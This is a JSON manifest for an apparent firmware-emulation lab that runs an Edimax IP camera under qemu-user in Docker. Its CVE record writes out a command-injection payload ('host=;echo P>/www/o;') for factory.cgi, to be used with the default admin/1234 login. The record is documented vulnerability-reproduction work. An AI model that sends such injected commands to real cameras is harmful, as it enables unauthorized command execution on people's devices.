@@ -1,0 +1,140 @@
+{
+  "schema": 1,
+  "software": "Edimax IC-5150W / IC-5160GC / IC-7113W / IC-3140W IP camera",
+  "version": "3.10",
+  "images": [
+    {
+      "role": "firmware",
+      "tag": "edimax_ic5150w_full:3.10",
+      "digest": "sha256:871f2b17bcd428f5a6da2c82d8205403e7a8554de1e885ca275344957989735e",
+      "fidelity": "rootfs-userspace",
+      "firmware": {
+        "vendor": "Edimax",
+        "product": "IC-5150W (Edimax IC series IP camera; Ralink/MediaTek MIPS32 little-endian, uClibc 0.9.28, lighttpd 1.4.28-devel-2621, CGI binary /www/ipcam_cgi)",
+        "version": "3.10",
+        "filename": "IC-5150W_3.10.bin",
+        "source": "Edimax 官方下载 https://download.edimax.com/mw/cufiles/files/download/Firmware/IC-5150W_3.10.zip （Edimax 支持站下载列表 https://www.edimax.com/edimax/download/ajax_download/get_download_list/2/global/download/ic-5150w// 中的 Firmware 条目；2026-12-23 下载；zip sha256 aa3618d293eded8fc4da55b5331eb40fa94d83fe9032a7c8ab1912365a610a03）",
+        "sha256": "48c9254dc47537b96b103d558cb7ea09ecb8116b8c3d9853a445f02bda2ed977",
+        "rootfs_sha256": "a094cb81459439960055103ecbd55a41531c2790855e2a5fa6fc28d998413b05",
+        "extraction_tool": "python3: .bin @0x80 为 uImage 头（MIPS，LZMA 压缩）→ lzma FORMAT_ALONE 解出 11.5 MB 内核；内核内 @0x3af000 的 XZ 流解出 25.8 MB cpio-newc initramfs（1072 条目 / 174 符号链接）；按路径规范化（去掉前导 /，拒绝 .. 逃逸）解包到 rootfs/ 并检查符号链接不越界",
+        "requested_version": "3.10",
+        "fallback": false,
+        "restart": true,
+        "modifications": [
+          "原厂 rootfs 全量提取，未删改/未裁包瘦身（1072 cpio 条目、174 符号链接）；cpio 中的字符/块设备节点因非 root 未 mknod，容器 /dev 由 Docker 提供。",
+          "新增 /emu/qemu-mipsel-static（qemu-user 7.2.22，Debian qemu-user-static 的 qemu-mipsel-static，x86_64 静态，sha256 695eaf6c502c7e6615199dd8e01979ee43c04f2d74d08bb4eb3534630e56f5ff）；不注册宿主 binfmt，不使用 --privileged/--cap-add/--device/--network host。",
+          "新增 /emu/busybox（x86_64 静态 busybox:musl 1.38.0，sha256 3d366d1a2e500f188f0fe72e5fa2020db800c3f1654c697e55026c565f642a42）及 /emu 下的 applet 符号链接；PATH 以 /emu 开头。",
+          "原厂 /bin/busybox 移至 /bin/busybox.real；/bin/sh 改为 2 行 shim '#!/emu/busybox sh' + 'exec /emu/qemu-mipsel-static /bin/busybox.real sh \"$@\"'。原因：qemu-user 未注册 binfmt 时无法 execve 另一个 MIPS ELF（实测 ENOEXEC），ipcam_cgi 的 system() 需要 /bin/sh。",
+          "原厂 /www/ipcam_cgi 移至 /www/ipcam_cgi.real；/www/ipcam_cgi 改为 shim（exec /emu/qemu-mipsel-static /www/ipcam_cgi.real \"$@\"）。原因：lighttpd mod_cgi 需要 execve /www/camera-cgi/private/factory.cgi（符号链接 -> /www/ipcam_cgi）。",
+          "原厂 /bin/lighttpd 移至 /bin/lighttpd.real；/bin/lighttpd 改为同样的 qemu shim。",
+          "新增 /emu/ipcam-sock-responder（自编译 x86_64 静态 C 程序，sha256 fda5757d871143ef688a853ce2cd5816d96a76f5a251655ce6955309b703d70a）：监听 /tmp/ipcamSocket，读 304 字节 CGI 命令请求后回 304 个零字节并关闭。原因：原厂 /bin/ipcam 守护进程依赖 /dev/mtdblock0-4 的 flash 内容与摄像头硬件（实测零填充 flash 下只执行两条 gpio 命令就进入 sleep 循环，不创建 /tmp/ipcamSocket），无法在无硬件环境初始化；ipcam_cgi 启动时向 /tmp/ipcamSocket 发 304 字节请求（cmd=0x11 + REMOTE_USER/密码/组），端点不存在时 segfault。CGI 仍从 /tmp/ipcamConfig.xml 读取配置。",
+          "预置 /tmp/ipcamConfig.xml（最小合法配置文档 <IPCamera></IPCamera>）。",
+          "预置 /tmp/lighttpd.conf：由原厂 /bin/ipcam 内嵌的 10286 字节模板（直接编译进 ipcam 的字符串）渲染：server.port=80、auth.backend=\"htdigest\"、guest 行启用、其余原样（含 '/camera-cgi/private/factory.cgi' => (\"group\" => \"sysadmin\") 等 auth.require 规则）。另外追加 1 行 setenv.add-environment = ( \"PATH\" => \"/emu:/bin:/sbin:/usr/bin:/usr/sbin\" )（仿真支持：CGI 子进程需要找到 /emu 下的 x86 命令；真机由 init 提供 PATH）。",
+          "预置 /tmp/lighttpd.user：单行 htdigest 记录 'admin:Network Camera:<md5(admin:Network Camera:1234)>:ffffffff:sysadmin'。该文件原厂由 /bin/ipcam 启动时按内嵌格式 \"%s:%s:%s:%s:sysadmin\" 生成；字段含义与格式由实测确认（第 1 用户、第 2 realm、第 3 MD5 摘要、第 4 权限位掩码（hex）、第 5 group）。默认管理员 admin/1234 取自 ipcam 内嵌默认值。",
+          "新增 /entrypoint.sh（x86 busybox sh，PID1）：建 /tmp /var/{log,run,tmp,lock}；启动 /emu/ipcam-sock-responder；用 while 循环运行原厂 /bin/lighttpd.real（经 qemu-mipsel-static）。qemu-user 下 lighttpd 偶发 SIGSEGV（见 emulation.limitations），循环负责在 ~1 秒内重启（真机由 /bin/runWebServer.sh 的 lighttpd-angel 守护）。未运行原厂 /bin/ipcam、eventServer、/etc_ro/rcS 等。"
+        ]
+      },
+      "emulation": {
+        "mode": "qemu-user",
+        "arch": "mipsel",
+        "limitations": [
+          "qemu-user 用户态仿真，不是整机/内核级仿真：无 guest 内核，无 /dev/mtdblock*、/proc/gpio、无无线（rt2860v2）、无摄像头模块（mxcam/uvcvideo）、无 GPIO/LED/看门狗等硬件接口。",
+          "原厂 /bin/ipcam 守护进程未运行（需要真实 flash 的 HW info/配置与摄像头硬件；实测在零填充 mtdblock 上只执行两条 gpio 命令后卡在 sleep 循环，不生成 /tmp/ipcamSocket 和 /tmp/lighttpd.conf）。其 unix socket 端点 /tmp/ipcamSocket 由最小应答器替代（应答 304 字节零，不解析内容）；/tmp/ipcamConfig.xml 是预置的最小 <IPCamera/> 文档，因此依赖设备配置值的页面/CGI 不会得到真实默认值（工厂测试 testIperf 路径不依赖配置值）。",
+          "原厂 /etc_ro/rcS 未执行（桥接/防火墙/内核模块/服务启动在容器内不可用）；镜像只启动原厂 lighttpd（+ 最小 socket 应答器）。",
+          "qemu-user 无 binfmt 时不能 execve 另一个 MIPS ELF：/bin/sh、/bin/lighttpd、/www/ipcam_cgi 是 x86 busybox sh shim（exec qemu-mipsel-static <原厂二进制>）。因此 shell 内建命令可用、/emu 下的 x86 busybox applet 可用（PATH=/emu 首位），但 /bin/iperf 等 MIPS-only 程序被 shell 调起时会因 ENOEXEC 报 'syntax error'（不影响命令注入路径）。",
+          "在 qemu-user 下原厂 lighttpd 部分请求响应后偶发 SIGSEGV（si_addr=0x10，出现在请求完成后的 select 超时路径），由 entrypoint 的 supervisor 循环在 ~1 秒内重启；客户端需要重试（PoC 已实现）。",
+          "/tmp/lighttpd.conf 相比原厂模板追加了 1 行 setenv.add-environment PATH（仿真支持）；/tmp/lighttpd.user 为预置合成凭据。",
+          "容器 /dev、/etc/hosts、/etc/resolv.conf 由 Docker 提供；时区 UTC；无 NTP。",
+          "默认口令弱（admin/1234，原厂默认；401 响应 Digest realm=\"Network Camera\"），docker run -P 会发布到宿主全部接口，仅限本地隔离实验，严禁暴露公网/不可信网络。"
+        ]
+      },
+      "checks": [
+        {
+          "name": "web-auth-401",
+          "protocol": "http",
+          "port": 80,
+          "path": "/",
+          "expect_code": 401,
+          "expect_body": "401 - Unauthorized"
+        },
+        {
+          "name": "factory-cgi-auth-401",
+          "protocol": "http",
+          "port": 80,
+          "path": "/camera-cgi/private/factory.cgi?testIperf=1&host=1.2.3.4&testTime=1",
+          "expect_code": 401,
+          "expect_body": "401 - Unauthorized"
+        },
+        {
+          "name": "index-asp-auth-401",
+          "protocol": "http",
+          "port": 80,
+          "path": "/index.asp",
+          "expect_code": 401,
+          "expect_body": "401 - Unauthorized"
+        },
+        {
+          "name": "tcp-80",
+          "protocol": "tcp",
+          "port": 80
+        }
+      ],
+      "tar_sha256": "c59a1d4ec4b037aea27e491359835d13a97ff70ecb13c663fca96d19b3e0ab4f",
+      "tar_bytes": 39805952,
+      "verification": {
+        "ok": true,
+        "image_digest": "sha256:871f2b17bcd428f5a6da2c82d8205403e7a8554de1e885ca275344957989735e",
+        "verified_at": "2026-12-23T17:59:07Z",
+        "checks_total": 4,
+        "checks_passed": 4,
+        "results": [
+          {
+            "name": "web-auth-401",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 401"
+          },
+          {
+            "name": "factory-cgi-auth-401",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 401"
+          },
+          {
+            "name": "index-asp-auth-401",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 401"
+          },
+          {
+            "name": "tcp-80",
+            "ok": true,
+            "protocol": "tcp",
+            "port": 80,
+            "observed": "tcp connect ok"
+          }
+        ],
+        "restart_ok": true
+      }
+    }
+  ],
+  "cves": [
+    {
+      "id": "CVE-2026-156910",
+      "title": "CVE-2026-156910 — Edimax IC-5150W 3.10 /camera-cgi/private/factory.cgi host 参数 OS 命令注入（testIperf）",
+      "verdict": "PASS",
+      "evidence": "authenticated (digest admin:1234) GET /camera-cgi/private/factory.cgi?testIperf=1&host=;echo P>/www/o;&testTime=1 -> response echoes injected cmd `/bin/iperf -c ;echo P>/www/o; ...`; the shell builtin echo wrote P into the document root and GET /o returns HTTP 200 body 'P'; controls: no-auth -> 401, benign host 1.2.3.4 echoes cmd but /c stays 404",
+      "poc": "poc/cve-2026-156910.py",
+      "report": "REPORT-CVE-2026-156910.md",
+      "verified_on": "sha256:871f2b17bcd428f5a6da2c82d8205403e7a8554de1e885ca275344957989735e",
+      "verified_at": "2026-12-23T18:01:14Z",
+      "nonce": "RV-0132e89c611deaaca8d8dd49",
+      "pcap": "evidence/CVE-2026-156910.pcap",
+      "pcap_sha256": "22c2745a826d1db40a353d029000923eff25d9c1bd12c0a71a2b9ca154f260fc",
+      "pcap_packets": 80
+    }
+  ]
+}
